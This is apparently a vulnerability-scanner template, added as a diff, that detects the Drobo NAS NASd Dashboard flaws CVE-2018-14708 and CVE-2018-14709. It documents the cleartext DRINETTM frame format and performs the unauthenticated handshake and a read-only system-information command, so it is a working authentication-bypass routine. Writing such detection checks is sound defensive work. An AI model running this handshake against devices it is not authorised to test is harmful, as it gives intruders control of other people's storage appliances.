@@ -1,0 +1,403 @@
+# Drobo 5N / 5N2 NAS — NASd Drobo Dashboard API: missing transport security
+# (CVE-2018-14708) and insufficient authentication (CVE-2018-14709).
+#
+# Ported from OpenVAS/Greenbone NVT `2019/drobo/gb_drobo_nas_nasd_mult_vuln.nasl`
+# (OID 1.3.6.1.4.1.25623.1.0.142111, GPL-2.0-or-later) and its detection
+# `gb_drobo_nasd_detect.nasl`; frame layout cross-checked with the public PoC
+# EDB-48214 ("Drobo 5N2 4.1.1 - NASd Missing Authentication", nasty.py).
+#
+# Protocol (cleartext, no credentials):
+#   - TCP 5000 (status port): on connect NASd pushes an <ESATMUpdate> XML
+#     document carrying the device id: <mESAID>drb131001a00527</mESAID>
+#     (identical to <mSerial> on the 5N2).
+#   - TCP 5001 (command port): every frame is a 16-byte preamble
+#       "DRINETTM" | type u8 | 01 00 00 | u32be body length
+#     Handshake: type 07, body = ESAID padded to 16 bytes | 4 x 00 | ESAID
+#     padded to 16 bytes | NUL padding to 220 bytes (0xdc). NASd answers with a
+#     framed (empty) reply. Command: type 0a, body =
+#       <?xml ...?><TMCmd><CmdID>61</CmdID><ESAID>…</ESAID></TMCmd> + NUL
+#     CmdID 61 returns the system information (temperature, uptime). The ESAID
+#     the device itself broadcasts on 5000 is the only "authentication".
+#
+# Detection (read-only): read the ESAID from the 5000 greeting, perform the
+# handshake on 5001 and send CmdID 61. The finding needs a reply frame with
+# the DRINETTM magic and the command-reply type 8a (EDB-48214), and reply text
+# carrying both "Temperature" and "UpTime" — live system data obtained with no
+# credential, over a cleartext channel (QoD 75). Nothing is changed on the
+# device.
+#
+# Better than the NVT: the NVT sends the three frames back to back and reads
+# once, so a device that answers the handshake first (as EDB-48214 documents)
+# can leave the command reply unread; here each frame gets its own read, plus a
+# late re-read after the engine's 500 ms idle cut. The status connection stays
+# open during the whole command exchange (EDB-48214: "Connect to the stat port.
+# This is required for the cmd port to work."). The handshake uses <mESAID>
+# (as the NVT) and, when the device announces a different <mSerial> (the id
+# EDB-48214 uses), a second session retries with the serial. The id length is
+# not assumed to be 15.
+uid: e24d7fa5-be71-4e83-a02b-eff01b117017
+name: "Drobo NAS NASd Dashboard API unauthenticated cleartext command access"
+description: |
+  Reads the device identifier (ESAID) that the Drobo NAS NASd service
+  announces on TCP 5000, then opens the NASd command port (TCP 5001), performs
+  the Drobo Dashboard handshake with that public identifier only and sends the
+  read-only system-information command (CmdID 61). The finding is confirmed
+  when the device answers, without any credential and over a cleartext
+  channel, with a command reply frame carrying its live temperature and uptime.
+  Nothing is changed on the device.
+cves: [CVE-2018-14708, CVE-2018-14709]
+cvss: 9.8
+severity: critical
+category: auth-bypass
+confidence_base: 0.30
+tags: [drobo, nas, nasd, drobo-dashboard, auth-bypass, cleartext, information-disclosure, tcp-5000, tcp-5001]
+# NASd's status port 5000 is reported by nmap as "upnp" (nmap-services) or
+# "unknown"; the command port is always TCP 5001.
+services: [upnp, unknown]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://nvd.nist.gov/vuln/detail/CVE-2018-14708"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2018-14709"
+  - "https://blog.securityevaluators.com/call-me-a-doctor-new-vulnerabilities-in-drobo5n2-4f1d885df7fc"
+  - "https://www.exploit-db.com/exploits/48214"
+
+steps:
+  - id: init
+    action: script
+    store_as: s
+    code: |
+      #{ drobo: false, esaid: "", alt: "", try2: false, used: "", found: false, temp: "", uptime: "" }
+
+  # 1 — status port greeting (read once more after a pause if it is late).
+  #     The status connection is kept open until the command exchange is over.
+  - id: open-status
+    action: tcp_open
+    handle: st
+    port: "{{port}}"
+    read_banner: true
+    timeout_secs: 10
+    store_as: g0
+
+  - id: init-late-greeting
+    action: script
+    store_as: g1
+    code: |
+      #{ response: () }
+
+  - id: wait-greeting
+    action: sleep
+    condition: "g0.connected == true && (type_of(g0.banner) != \"string\" || stridx(g0.banner, \"<ESATMUpdate>\") < 0)"
+    duration_ms: 1500
+
+  - id: read-greeting
+    action: tcp_send
+    handle: st
+    condition: "g0.connected == true && (type_of(g0.banner) != \"string\" || stridx(g0.banner, \"<ESATMUpdate>\") < 0)"
+    send: ""
+    store_as: g1
+
+  - id: parse-greeting
+    action: script
+    condition: "g0.connected == true"
+    store_as: s
+    code: |
+      let t = "";
+      if type_of(g0.banner) == "string" { t += g0.banner; }
+      if type_of(g1.response) == "string" { t += g1.response; }
+      if stridx(t, "<ESATMUpdate>") >= 0 {
+        let e = "";
+        let n = "";
+        let m = eregmatch("<mESAID>([A-Za-z0-9._-]{1,16})</mESAID>", t);
+        if type_of(m) == "array" && m.len() >= 2 { e = m[1]; }
+        let k = eregmatch("<mSerial>([A-Za-z0-9._-]{1,16})</mSerial>", t);
+        if type_of(k) == "array" && k.len() >= 2 { n = k[1]; }
+        if e == "" { e = n; }
+        if e != "" {
+          s.drobo = true;
+          s.esaid = e;
+          if n != "" && n != e { s.alt = n; }
+        }
+      }
+      s
+
+  # 2 — frames built from the announced id(s): the handshake body is the id
+  #     padded to 16 bytes, 4 x 00, the id padded to 16 bytes, NUL padding to
+  #     220 bytes; the command is CmdID 61 (system information).
+  - id: build
+    action: script
+    condition: "s.drobo == true"
+    store_as: x
+    code: |
+      let magic = hexstr("DRINETTM");
+      let out = #{ reply: magic + "8a" };
+      let ids = [s.esaid];
+      if s.alt != "" { ids.push(s.alt); }
+      let i = 0;
+      for id in ids {
+        let f16 = hexstr(id);
+        while strlen(f16) < 32 { f16 += "00"; }
+        let body = f16 + "00000000" + f16;
+        while strlen(body) < 440 { body += "00"; }
+        let hs = magic + "07010000" + p32be(strlen(body) / 2) + body;
+        let xml = "<?xml version=\"1.0\" encoding=\"UTF-8\" standalone=\"yes\"?><TMCmd><CmdID>61</CmdID><ESAID>" + id + "</ESAID></TMCmd>";
+        let cb = hexstr(xml) + "00";
+        let cmd = magic + "0a010000" + p32be(strlen(cb) / 2) + cb;
+        if i == 0 { out.hs1 = hs; out.cmd1 = cmd; } else { out.hs2 = hs; out.cmd2 = cmd; }
+        i += 1;
+      }
+      out
+
+  # 3 — command port (status connection still open): handshake + CmdID 61 with the ESAID.
+  - id: open-cmd1
+    action: tcp_open
+    handle: cm1
+    condition: "s.drobo == true"
+    port: "5001"
+    timeout_secs: 10
+    store_as: c1
+
+  - id: init-h1a
+    action: script
+    store_as: h1a
+    code: |
+      #{ responded: false, response: (), response_hex: () }
+
+  - id: init-h1b
+    action: script
+    store_as: h1b
+    code: |
+      #{ responded: false, response: (), response_hex: () }
+
+  - id: init-q1a
+    action: script
+    store_as: q1a
+    code: |
+      #{ responded: false, response: (), response_hex: () }
+
+  - id: init-q1b
+    action: script
+    store_as: q1b
+    code: |
+      #{ responded: false, response: (), response_hex: () }
+
+  - id: send-handshake1
+    action: tcp_send
+    handle: cm1
+    condition: "s.drobo == true && c1.connected == true"
+    send_hex: "{{x.hs1}}"
+    store_as: h1a
+
+  - id: wait-handshake1
+    action: sleep
+    condition: "s.drobo == true && c1.connected == true && h1a.responded == false"
+    duration_ms: 1000
+
+  - id: read-handshake1
+    action: tcp_send
+    handle: cm1
+    condition: "s.drobo == true && c1.connected == true && h1a.responded == false"
+    send: ""
+    store_as: h1b
+
+  - id: send-cmd1
+    action: tcp_send
+    handle: cm1
+    condition: "s.drobo == true && c1.connected == true"
+    send_hex: "{{x.cmd1}}"
+    store_as: q1a
+
+  - id: scan-cmd1
+    action: script
+    condition: "s.drobo == true && c1.connected == true"
+    store_as: s
+    code: |
+      let hx = "";
+      let tx = "";
+      for v in [h1a, h1b, q1a] {
+        if type_of(v.response_hex) == "string" { hx += v.response_hex; }
+        if type_of(v.response) == "string" { tx += v.response; }
+      }
+      let at = stridx(hx, x.reply);
+      if at >= 0 && at % 2 == 0 && stridx(tx, "Temperature") >= 0 && stridx(tx, "UpTime") >= 0 {
+        s.found = true;
+      }
+      s
+
+  - id: wait-cmd1
+    action: sleep
+    condition: "s.drobo == true && c1.connected == true && s.found == false"
+    duration_ms: 1500
+
+  - id: read-cmd1
+    action: tcp_send
+    handle: cm1
+    condition: "s.drobo == true && c1.connected == true && s.found == false"
+    send: ""
+    store_as: q1b
+
+  - id: close-cmd1
+    action: tcp_close
+    handle: cm1
+
+  - id: verdict1
+    action: script
+    condition: "s.drobo == true && c1.connected == true"
+    store_as: s
+    code: |
+      let hx = "";
+      let tx = "";
+      for v in [h1a, h1b, q1a, q1b] {
+        if type_of(v.response_hex) == "string" { hx += v.response_hex; }
+        if type_of(v.response) == "string" { tx += v.response; }
+      }
+      let at = stridx(hx, x.reply);
+      if at >= 0 && at % 2 == 0 && stridx(tx, "Temperature") >= 0 && stridx(tx, "UpTime") >= 0 {
+        s.found = true;
+        s.used = s.esaid;
+        let t = eregmatch("Temperature>\\s*([0-9.]{1,8})\\s*<", tx);
+        if type_of(t) == "array" && t.len() >= 2 { s.temp = t[1]; } else { s.temp = "present"; }
+        let u = eregmatch("UpTime>\\s*([0-9:. ]{1,24})\\s*<", tx);
+        if type_of(u) == "array" && u.len() >= 2 { s.uptime = u[1]; } else { s.uptime = "present"; }
+      }
+      s
+
+  # 4 — same exchange with <mSerial> when it differs from <mESAID>.
+  - id: plan-serial
+    action: script
+    condition: "s.drobo == true"
+    store_as: s
+    code: |
+      s.try2 = s.found == false && s.alt != "";
+      s
+
+  - id: open-cmd2
+    action: tcp_open
+    handle: cm2
+    condition: "s.drobo == true && s.try2 == true"
+    port: "5001"
+    timeout_secs: 10
+    store_as: c2
+
+  - id: init-h2a
+    action: script
+    store_as: h2a
+    code: |
+      #{ responded: false, response: (), response_hex: () }
+
+  - id: init-h2b
+    action: script
+    store_as: h2b
+    code: |
+      #{ responded: false, response: (), response_hex: () }
+
+  - id: init-q2a
+    action: script
+    store_as: q2a
+    code: |
+      #{ responded: false, response: (), response_hex: () }
+
+  - id: init-q2b
+    action: script
+    store_as: q2b
+    code: |
+      #{ responded: false, response: (), response_hex: () }
+
+  - id: send-handshake2
+    action: tcp_send
+    handle: cm2
+    condition: "s.drobo == true && s.try2 == true && c2.connected == true"
+    send_hex: "{{x.hs2}}"
+    store_as: h2a
+
+  - id: wait-handshake2
+    action: sleep
+    condition: "s.drobo == true && s.try2 == true && c2.connected == true && h2a.responded == false"
+    duration_ms: 1000
+
+  - id: read-handshake2
+    action: tcp_send
+    handle: cm2
+    condition: "s.drobo == true && s.try2 == true && c2.connected == true && h2a.responded == false"
+    send: ""
+    store_as: h2b
+
+  - id: send-cmd2
+    action: tcp_send
+    handle: cm2
+    condition: "s.drobo == true && s.try2 == true && c2.connected == true"
+    send_hex: "{{x.cmd2}}"
+    store_as: q2a
+
+  - id: scan-cmd2
+    action: script
+    condition: "s.drobo == true && s.try2 == true && c2.connected == true"
+    store_as: s
+    code: |
+      let hx = "";
+      let tx = "";
+      for v in [h2a, h2b, q2a] {
+        if type_of(v.response_hex) == "string" { hx += v.response_hex; }
+        if type_of(v.response) == "string" { tx += v.response; }
+      }
+      let at = stridx(hx, x.reply);
+      if at >= 0 && at % 2 == 0 && stridx(tx, "Temperature") >= 0 && stridx(tx, "UpTime") >= 0 {
+        s.found = true;
+      }
+      s
+
+  - id: wait-cmd2
+    action: sleep
+    condition: "s.drobo == true && s.try2 == true && c2.connected == true && s.found == false"
+    duration_ms: 1500
+
+  - id: read-cmd2
+    action: tcp_send
+    handle: cm2
+    condition: "s.drobo == true && s.try2 == true && c2.connected == true && s.found == false"
+    send: ""
+    store_as: q2b
+
+  - id: close-cmd2
+    action: tcp_close
+    handle: cm2
+
+  - id: verdict2
+    action: script
+    condition: "s.drobo == true && s.try2 == true && c2.connected == true"
+    store_as: s
+    code: |
+      let hx = "";
+      let tx = "";
+      for v in [h2a, h2b, q2a, q2b] {
+        if type_of(v.response_hex) == "string" { hx += v.response_hex; }
+        if type_of(v.response) == "string" { tx += v.response; }
+      }
+      let at = stridx(hx, x.reply);
+      if at >= 0 && at % 2 == 0 && stridx(tx, "Temperature") >= 0 && stridx(tx, "UpTime") >= 0 {
+        s.found = true;
+        s.used = s.alt;
+        let t = eregmatch("Temperature>\\s*([0-9.]{1,8})\\s*<", tx);
+        if type_of(t) == "array" && t.len() >= 2 { s.temp = t[1]; } else { s.temp = "present"; }
+        let u = eregmatch("UpTime>\\s*([0-9:. ]{1,24})\\s*<", tx);
+        if type_of(u) == "array" && u.len() >= 2 { s.uptime = u[1]; } else { s.uptime = "present"; }
+      }
+      s
+
+  - id: close-status
+    action: tcp_close
+    handle: st
+
+  - id: report
+    action: match
+    source: s.found
+    pattern: "^true$"
+    condition: "s.found == true"
+    on_match:
+      finding:
+        title: "Drobo NAS NASd answers Dashboard commands without authentication"
+        description: "The Drobo NASd service announced its device identifier ({{s.used}}) on TCP {{port}}, then accepted a Drobo Dashboard handshake built from that public identifier alone on TCP 5001 and returned the system information (temperature and uptime) for the CmdID 61 command. NASd authenticates Dashboard clients only by this broadcast identifier (CVE-2018-14709) and exchanges every command and reply in cleartext (CVE-2018-14708), so anyone on the network can drive the Dashboard API, including the configuration and restart commands."
+        remediation: "Drobo will not release a fix. Restrict TCP 5000 and 5001 on the NAS to the management hosts that run Drobo Dashboard (firewall or isolated management VLAN), or replace the device."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "TCP {{port}}: <ESATMUpdate> greeting, device id {{s.used}}; TCP 5001: DRINETTM handshake + CmdID 61 without credentials returned Temperature={{s.temp}}, UpTime={{s.uptime}}"
